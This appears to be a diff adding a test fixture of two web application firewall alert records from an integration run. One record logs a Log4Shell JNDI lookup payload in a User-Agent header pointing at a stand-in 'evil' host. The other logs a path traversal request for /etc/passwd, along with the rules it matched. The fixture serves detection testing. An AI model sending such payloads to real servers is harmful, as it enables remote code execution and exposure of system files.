@@ -1,0 +1,426 @@
+[
+  {
+    "capacity": 1,
+    "created_at": "2026-10-29T18:05:44Z",
+    "decisions": null,
+    "events": [
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:901340"
+          },
+          {
+            "key": "message",
+            "value": "Enabling body inspection"
+          },
+          {
+            "key": "uri",
+            "value": "/"
+          },
+          {
+            "key": "matched_zones",
+            "value": "REQBODY_PROCESSOR"
+          },
+          {
+            "key": "data"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "ACCEPTANCE.TEST:18443"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:43 +0000 UTC"
+      },
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:944150"
+          },
+          {
+            "key": "message",
+            "value": "Potential Remote Command Execution: Log4j / Log4shell"
+          },
+          {
+            "key": "uri",
+            "value": "/"
+          },
+          {
+            "key": "matched_zones",
+            "value": "REQUEST_HEADERS.User-Agent"
+          },
+          {
+            "key": "data"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "ACCEPTANCE.TEST:18443"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:43 +0000 UTC"
+      },
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:949110"
+          },
+          {
+            "key": "message",
+            "value": "Inbound Anomaly Score Exceeded (Total Score: 5)"
+          },
+          {
+            "key": "uri",
+            "value": "/"
+          },
+          {
+            "key": "matched_zones",
+            "value": "TX.blocking_inbound_anomaly_score"
+          },
+          {
+            "key": "data"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "ACCEPTANCE.TEST:18443"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:43 +0000 UTC"
+      },
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:980170"
+          },
+          {
+            "key": "message",
+            "value": "Anomaly Scores: (Inbound Scores: blocking=5, detection=5, per_pl=5-0-0-0, threshold=5) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=4) - (SQLI=0, XSS=0, RFI=0, LFI=0, RCE=5, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=5)"
+          },
+          {
+            "key": "uri",
+            "value": "/"
+          },
+          {
+            "key": "matched_zones",
+            "value": "UNKNOWN"
+          },
+          {
+            "key": "data"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "ACCEPTANCE.TEST:18443"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:43 +0000 UTC"
+      }
+    ],
+    "events_count": 4,
+    "id": 5,
+    "kind": "waf",
+    "labels": null,
+    "leakspeed": "",
+    "machine_id": "npc",
+    "message": "WAF out-of-band match: anomaly score out-of-band: rce: 5, anomaly: 5,  from 198.51.100.7 (127.0.0.1)",
+    "meta": [
+      {
+        "key": "matched_zones",
+        "value": "[\"REQUEST_HEADERS.User-Agent\"]"
+      },
+      {
+        "key": "user_agent",
+        "value": "[\"${jndi:ldap://evil/x}\"]"
+      },
+      {
+        "key": "method",
+        "value": "[\"GET\"]"
+      },
+      {
+        "key": "name",
+        "value": "[\"native_rule:944150\"]"
+      },
+      {
+        "key": "msg",
+        "value": "[\"Potential Remote Command Execution: Log4j / Log4shell\"]"
+      },
+      {
+        "key": "target_uri",
+        "value": "[\"/\"]"
+      },
+      {
+        "key": "ja4h",
+        "value": "[\"ge11nn040000_b1d8b30e744b_000000000000_000000000000\"]"
+      }
+    ],
+    "scenario": "anomaly score out-of-band: rce: 5, anomaly: 5, ",
+    "scenario_hash": "",
+    "scenario_version": "",
+    "simulated": false,
+    "source": {
+      "ip": "198.51.100.7",
+      "scope": "Ip",
+      "value": "198.51.100.7"
+    },
+    "start_at": "2026-10-29T18:05:43Z",
+    "stop_at": "2026-10-29T18:05:43Z",
+    "uuid": "ccb92500-5811-4931-9d4f-e36674e81ee0"
+  },
+  {
+    "capacity": 1,
+    "created_at": "2026-10-29T18:05:39Z",
+    "decisions": null,
+    "events": [
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:901340"
+          },
+          {
+            "key": "message",
+            "value": "Enabling body inspection"
+          },
+          {
+            "key": "uri",
+            "value": "/?file=../../../../etc/passwd"
+          },
+          {
+            "key": "matched_zones",
+            "value": "REQBODY_PROCESSOR"
+          },
+          {
+            "key": "data"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "acceptance.test"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:38 +0000 UTC"
+      },
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:930100"
+          },
+          {
+            "key": "message",
+            "value": "Path Traversal Attack (/../) or (/.../)"
+          },
+          {
+            "key": "uri",
+            "value": "/?file=../../../../etc/passwd"
+          },
+          {
+            "key": "matched_zones",
+            "value": "REQUEST_URI_RAW,ARGS.file,ARGS.file"
+          },
+          {
+            "key": "data",
+            "value": "Matched Data: /../ found within REQUEST_URI_RAW: /?file=../../../../etc/passwd"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "acceptance.test"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:38 +0000 UTC"
+      },
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:930110"
+          },
+          {
+            "key": "message",
+            "value": "Path Traversal Attack (/../) or (/.../)"
+          },
+          {
+            "key": "uri",
+            "value": "/?file=../../../../etc/passwd"
+          },
+          {
+            "key": "matched_zones",
+            "value": "REQUEST_URI,ARGS.file,ARGS.file"
+          },
+          {
+            "key": "data",
+            "value": "Matched Data: /../ found within REQUEST_URI: /?file=../../../../etc/passwd"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "acceptance.test"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:38 +0000 UTC"
+      },
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:930120"
+          },
+          {
+            "key": "message",
+            "value": "OS File Access Attempt"
+          },
+          {
+            "key": "uri",
+            "value": "/?file=../../../../etc/passwd"
+          },
+          {
+            "key": "matched_zones",
+            "value": "ARGS.file,ARGS.file"
+          },
+          {
+            "key": "data",
+            "value": "Matched Data: etc/passwd found within ARGS:file: ../../../../etc/passwd"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "acceptance.test"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:38 +0000 UTC"
+      },
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:932160"
+          },
+          {
+            "key": "message",
+            "value": "Remote Command Execution: Unix Shell Code Found"
+          },
+          {
+            "key": "uri",
+            "value": "/?file=../../../../etc/passwd"
+          },
+          {
+            "key": "matched_zones",
+            "value": "ARGS.file,ARGS.file"
+          },
+          {
+            "key": "data",
+            "value": "Matched Data: etc/passwd found within ARGS:file: ../../../../etc/passwd"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "acceptance.test"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:38 +0000 UTC"
+      },
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:949110"
+          },
+          {
+            "key": "message",
+            "value": "Inbound Anomaly Score Exceeded (Total Score: 50)"
+          },
+          {
+            "key": "uri",
+            "value": "/?file=../../../../etc/passwd"
+          },
+          {
+            "key": "matched_zones",
+            "value": "TX.blocking_inbound_anomaly_score"
+          },
+          {
+            "key": "data"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "acceptance.test"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:38 +0000 UTC"
+      },
+      {
+        "meta": [
+          {
+            "key": "rule_name",
+            "value": "native_rule:980170"
+          },
+          {
+            "key": "message",
+            "value": "Anomaly Scores: (Inbound Scores: blocking=50, detection=50, per_pl=50-0-0-0, threshold=5) - (Outbound Scores: blocking=0, detection=0, per_pl=0-0-0-0, threshold=4) - (SQLI=0, XSS=0, RFI=0, LFI=40, RCE=10, PHPI=0, HTTP=0, SESS=0, COMBINED_SCORE=50)"
+          },
+          {
+            "key": "uri",
+            "value": "/?file=../../../../etc/passwd"
+          },
+          {
+            "key": "matched_zones",
+            "value": "UNKNOWN"
+          },
+          {
+            "key": "data"
+          },
+          {
+            "key": "target_fqdn",
+            "value": "acceptance.test"
+          }
+        ],
+        "timestamp": "2026-10-29 18:05:38 +0000 UTC"
+      }
+    ],
+    "events_count": 7,
+    "id": 4,
+    "kind": "waf",
+    "labels": null,
+    "leakspeed": "",
+    "machine_id": "npc",
+    "message": "WAF out-of-band match: anomaly score out-of-band: lfi: 40, rce: 10, anomaly: 50,  from 198.51.100.7 (127.0.0.1)",
+    "meta": [
+      {
+        "key": "target_uri",
+        "value": "[\"/?file=../../../../etc/passwd\"]"
+      },
+      {
+        "key": "user_agent",
+        "value": "[\"npc-integration\"]"
+      },
+      {
+        "key": "method",
+        "value": "[\"GET\"]"
+      },
+      {
+        "key": "msg",
+        "value": "[\"Path Traversal Attack (/../) or (/.../)\",\"OS File Access Attempt\",\"Remote Command Execution: Unix Shell Code Found\"]"
+      },
+      {
+        "key": "matched_zones",
+        "value": "[\"REQUEST_URI_RAW\",\"ARGS.file\",\"REQUEST_URI\"]"
+      },
+      {
+        "key": "name",
+        "value": "[\"native_rule:930100\",\"native_rule:930110\",\"native_rule:930120\",\"native_rule:932160\"]"
+      },
+      {
+        "key": "ja4h",
+        "value": "[\"ge11nn040000_b1d8b30e744b_000000000000_000000000000\"]"
+      }
+    ],
+    "scenario": "anomaly score out-of-band: lfi: 40, rce: 10, anomaly: 50, ",
+    "scenario_hash": "",
+    "scenario_version": "",
+    "simulated": false,
+    "source": {
+      "ip": "198.51.100.7",
+      "scope": "Ip",
+      "value": "198.51.100.7"
+    },
+    "start_at": "2026-10-29T18:05:38Z",
+    "stop_at": "2026-10-29T18:05:38Z",
+    "uuid": "59bedef5-87d1-4c94-970a-69fc7e935fab"
+  }
+]
